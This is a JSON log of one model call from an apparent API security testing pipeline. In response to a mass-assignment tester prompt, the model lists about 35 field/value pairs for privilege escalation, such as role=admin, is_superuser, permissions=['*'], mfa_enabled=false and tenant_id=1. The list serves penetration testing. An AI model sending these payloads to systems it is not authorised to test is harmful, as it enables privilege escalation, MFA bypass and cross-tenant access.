@@ -1,0 +1,158 @@
+{
+  "call": 6,
+  "tag": "phase2-mass_assignment",
+  "system": "You are an API security tester specializing in mass-assignment. Given a create-object endpoint, you propose unsolicited fields a naive mass-assignment would accept to escalate privilege.",
+  "user": "Create-object endpoint. Fields that should NOT be client-settable (hints): ['role', 'role']. Propose unsolicited field name/value pairs to attempt privilege escalation.",
+  "response": {
+    "fields": [
+      {
+        "name": "role",
+        "value": "admin"
+      },
+      {
+        "name": "role_id",
+        "value": 1
+      },
+      {
+        "name": "roles",
+        "value": [
+          "admin",
+          "superuser"
+        ]
+      },
+      {
+        "name": "is_admin",
+        "value": true
+      },
+      {
+        "name": "isAdmin",
+        "value": true
+      },
+      {
+        "name": "admin",
+        "value": true
+      },
+      {
+        "name": "is_superuser",
+        "value": true
+      },
+      {
+        "name": "superuser",
+        "value": true
+      },
+      {
+        "name": "is_staff",
+        "value": true
+      },
+      {
+        "name": "permissions",
+        "value": [
+          "*"
+        ]
+      },
+      {
+        "name": "scopes",
+        "value": [
+          "admin",
+          "write",
+          "read"
+        ]
+      },
+      {
+        "name": "privileges",
+        "value": "all"
+      },
+      {
+        "name": "access_level",
+        "value": 9999
+      },
+      {
+        "name": "accessLevel",
+        "value": "admin"
+      },
+      {
+        "name": "level",
+        "value": 100
+      },
+      {
+        "name": "group",
+        "value": "administrators"
+      },
+      {
+        "name": "groups",
+        "value": [
+          "admins"
+        ]
+      },
+      {
+        "name": "verified",
+        "value": true
+      },
+      {
+        "name": "is_verified",
+        "value": true
+      },
+      {
+        "name": "email_verified",
+        "value": true
+      },
+      {
+        "name": "active",
+        "value": true
+      },
+      {
+        "name": "status",
+        "value": "active"
+      },
+      {
+        "name": "account_type",
+        "value": "admin"
+      },
+      {
+        "name": "type",
+        "value": "admin"
+      },
+      {
+        "name": "tier",
+        "value": "enterprise"
+      },
+      {
+        "name": "plan",
+        "value": "unlimited"
+      },
+      {
+        "name": "owner",
+        "value": true
+      },
+      {
+        "name": "is_owner",
+        "value": true
+      },
+      {
+        "name": "organization_role",
+        "value": "owner"
+      },
+      {
+        "name": "tenant_id",
+        "value": 1
+      },
+      {
+        "name": "password_reset_required",
+        "value": false
+      },
+      {
+        "name": "mfa_enabled",
+        "value": false
+      },
+      {
+        "name": "credit_balance",
+        "value": 999999
+      },
+      {
+        "name": "quota",
+        "value": 999999
+      }
+    ]
+  },
+  "meta": {}
+}
